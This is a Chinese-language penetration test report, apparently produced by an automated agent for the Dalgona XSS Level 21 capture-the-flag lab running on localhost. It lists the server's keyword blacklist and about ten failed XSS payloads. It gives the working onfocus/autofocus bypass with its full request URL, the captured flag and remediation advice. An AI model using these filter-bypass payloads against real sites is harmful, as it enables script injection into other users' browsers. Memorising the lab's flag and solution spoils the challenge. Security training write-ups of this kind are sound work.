@@ -1,0 +1,181 @@
+# Dalgona XSS Level 21 渗透测试报告
+
+## 1. 概述
+
+### 1.1 任务目标
+
+对目标地址 `http://127.0.0.1:32791/` 执行 XSS 渗透测试，成功触发包含大写字母 'XSS' 的脚本执行（如 `alert('XSS')`），并捕获目标页面返回的 flag 值。
+
+### 1.2 测试范围
+
+- 目标: `http://127.0.0.1:32791/` (Dalgona XSS Level 21)
+- 服务器环境: Werkzeug/1.0.1 Python/2.7.18 (Flask)
+- 响应头: `X-XSS-Protection: 0`（浏览器 XSS 过滤器已关闭）
+- 覆盖路径: FACTS 中全部 36 个 URL（含核心页面、静态资源、目录路径）
+
+### 1.3 执行计划
+
+采用 6 阶段串行推进策略：
+
+| 阶段 | 任务名称 | 目标 |
+|------|----------|------|
+| 1-1 | 页面HTML源码获取与注入点定位 | 确认参数名与反射上下文 |
+| 1-2 | CSS与静态资源分析 | 排除静态资源中的过滤线索 |
+| 1-3 | XSS注入点探测与过滤机制识别 | 7组payload确定黑名单关键字 |
+| 1-4 | 绕过payload构造与执行验证 | 构造绕过payload并获取flag |
+| 1-5 | 备用攻击面探索 | 验证存储型/DOM型/隐藏API |
+| 1-6 | 渗透测试总结与RISK记录输出 | 汇总证据并落库 |
+
+## 2. 漏洞发现摘要
+
+| 字段 | 值 |
+|------|-----|
+| 目标 URL | `http://127.0.0.1:32791/page` |
+| 注入点 | GET 参数 `name` |
+| 风险类型 | 反射型 XSS (Reflected XSS) |
+| 严重性 | High |
+| Flag | `flag{1ed5a2a2-4910-4843-bfcf-61d3d8831730}` |
+
+## 3. 过滤机制分析
+
+### 3.1 过滤类型
+
+服务端大小写不敏感关键字黑名单。命中时不回显用户输入，返回 `Sorry you can't use: '{word}'`。
+
+### 3.2 已确认黑名单关键字
+
+| 关键字 | 拦截范围 |
+|--------|----------|
+| `script` | 子串匹配，同时拦截 `<script>`、`<ScRiPt>`、`javascript:` 等包含该子串的所有输入 |
+| `onload` | 事件属性名 |
+| `onmouseover` | 事件属性名 |
+| `onerror` | 事件属性名 |
+| `'` (单引号) | 字符级拦截，阻断 `alert('XSS')` 中的引号 |
+
+### 3.3 绕过尝试失败记录
+
+| Payload | 结果 | 原因 |
+|---------|------|------|
+| `<script>alert('XSS')</script>` | FAIL | `script` 关键字被拦截 |
+| `" onmouseover="alert('XSS')` | FAIL | `onmouseover` 关键字被拦截 |
+| `<svg/onload=alert('XSS')>` | FAIL | `onload` 关键字被拦截 |
+| `%3Cscript%3E` (URL编码) | FAIL | 服务端解码后再匹配，`script` 仍被拦截 |
+| `<ScRiPt>alert('XSS')</ScRiPt>` | FAIL | 大小写不敏感匹配，`script` 仍被拦截 |
+| `<img src=x onerror=alert('XSS')>` | FAIL | `onerror` 关键字被拦截 |
+| `<a href=javascript:alert('XSS')>` | FAIL | `javascript:` 包含 `script` 子串 |
+| `<input onfocus=alert('XSS') autofocus>` | FAIL | 单引号 `'` 被拦截 |
+| `<details open ontoggle=alert('XSS')>` | FAIL | 单引号 `'` 被拦截 |
+| `<marquee onstart=alert('XSS')>` | FAIL | 单引号 `'` 被拦截 |
+
+## 4. 成功绕过 Payload
+
+### 4.1 最终 Payload
+
+```
+<input onfocus=alert("XSS") autofocus>
+```
+
+### 4.2 完整请求 URL
+
+```
+http://127.0.0.1:32791/page?name=%3Cinput+onfocus%3Dalert%28%22XSS%22%29+autofocus%3E
+```
+
+### 4.3 绕过原理
+
+1. `onfocus` 不在事件属性黑名单中（黑名单仅含 onload/onmouseover/onerror）
+2. 双引号 `"` 不在字符黑名单中（仅单引号 `'` 被拦截）
+3. `autofocus` 属性使注入的 `<input>` 元素自动获得焦点，页面加载时立即触发 `onfocus` 事件
+4. `alert("XSS")` 执行时参数为大写 `XSS`，满足关卡判定条件
+
+### 4.4 成功响应证据
+
+服务端返回 HTTP 200，响应体包含：
+
+```
+Congratulations!<p> Here is the flag: flag{1ed5a2a2-4910-4843-bfcf-61d3d8831730}
+```
+
+## 5. 各子任务执行详情
+
+### 5.1 任务 1-1: 页面HTML源码获取与注入点定位
+
+**状态**: 完成 (4次工具调用, 0失败)
+
+**关键发现**:
+- `/page` 页面含 `<input type=text name=name placeholder="Enter your name...">` 表单字段
+- `name` 参数值被反射回显到 HTML 文本节点位置：`<input ...> {REFLECTED_VALUE}>`
+- 发送 `?name=test123` 时响应中出现 TypeError 提示，表明服务端存在 JS 验证逻辑
+- `/page/` 返回 404，确认唯一有效路径为 `/page`
+- `/page/static/css/xss/xss21.css` 返回 404（HTML中引用路径与实际可访问路径不一致）
+
+### 5.2 任务 1-2: CSS与静态资源分析
+
+**状态**: 完成 (3次工具调用, 0失败)
+
+**关键发现**:
+- `/static/css/xss/xss21.css` 返回 404，关卡专用CSS不存在
+- `/static/css/xss/index.css` 返回 200，内容为纯布局CSS，无过滤逻辑线索
+- `/static/css/style.css` 返回 200，内容为通用表单样式，无XSS相关代码
+- 结论：全部可访问静态资源均不泄露过滤规则，XSS过滤逻辑位于服务端Python代码中
+
+### 5.3 任务 1-3: XSS注入点探测与过滤机制识别
+
+**状态**: 完成 (2次工具调用, 0失败)
+
+**关键发现**:
+- 7组探测payload全部发送，每组有明确pass/fail判定
+- 确认过滤类型为服务端大小写不敏感关键字黑名单
+- 黑名单词：`script`、`onload`、`onmouseover`、`onerror`
+- URL编码和大小写混写均无法绕过
+
+### 5.4 任务 1-4: 绕过Payload构造与执行验证
+
+**状态**: 完成 (3次工具调用, 0失败)
+
+**关键发现**:
+- 成功payload：`<input onfocus=alert("XSS") autofocus>`
+- 绕过关键：双引号替代单引号 + onfocus替代黑名单事件属性
+- Flag已获取：`flag{1ed5a2a2-4910-4843-bfcf-61d3d8831730}`
+- cybersecurity-risk已落库（severity: high, type: xss）
+
+### 5.5 任务 1-5: 备用攻击面探索
+
+**状态**: 完成 (2次工具调用, 0失败)
+
+**关键发现**:
+- POST表单：`<form>` 未指定 `method="post"`，存储型XSS路径不存在
+- DOM型XSS：页面无内联 `<script>`，无 `location.hash`/`document.referrer` 读取逻辑
+- 隐藏路径：`/api/`、`/debug/`、`/admin/`、`/robots.txt` 均返回 404
+- 关键发现：单引号 `'` 也在黑名单中，5组非黑名单事件属性payload均因含 `'` 被拦截
+
+### 5.6 任务 1-6: 渗透测试总结与RISK记录输出
+
+**状态**: 完成 (2次工具调用, 0失败)
+
+**关键发现**:
+- 结构化汇总报告已输出
+- RISK记录已通过cybersecurity-risk工具落库
+- 全部攻击面结论明确
+
+## 6. 证据文件索引
+
+| 文件 | 路径 |
+|------|------|
+| 初始请求包 | `/home/djx/yakit-projects/temp/http-request-91324101.txt` |
+| 基准响应(test123) | `/home/djx/yakit-projects/temp/http-response-3687120905.txt` |
+| script拦截响应 | `/home/djx/yakit-projects/temp/http-response-2214080018.txt` |
+| 成功响应(flag) | `/home/djx/yakit-projects/temp/http-response-1310183436.txt` |
+| 批量探测结果 | `/home/djx/yakit-projects/temp/batch-http-results-3602391950.txt` |
+| 备用路径探测结果 | `/home/djx/yakit-projects/temp/batch-http-results-2404809603.txt` |
+
+## 7. 修复建议
+
+1. 采用输出编码（HTML Entity Encoding）替代关键字黑名单过滤
+2. 对用户输入进行上下文相关的转义处理，而非简单子串匹配
+3. 实施 Content-Security-Policy 头限制脚本执行来源
+4. 对事件属性名和特殊字符的过滤应使用白名单机制而非黑名单
+
+## 8. 结论
+
+本次渗透测试成功发现并利用了 Dalgona XSS Level 21 关卡中的反射型 XSS 漏洞。目标应用使用服务端关键字黑名单进行输入过滤，黑名单覆盖 `script`、`onload`、`onmouseover`、`onerror` 及单引号字符。通过组合使用未列入黑名单的 `onfocus` 事件属性、`autofocus` 自动触发机制以及双引号替代单引号，成功绕过全部过滤条件，触发 `alert("XSS")` 执行并获取 flag 值 `flag{1ed5a2a2-4910-4843-bfcf-61d3d8831730}`。
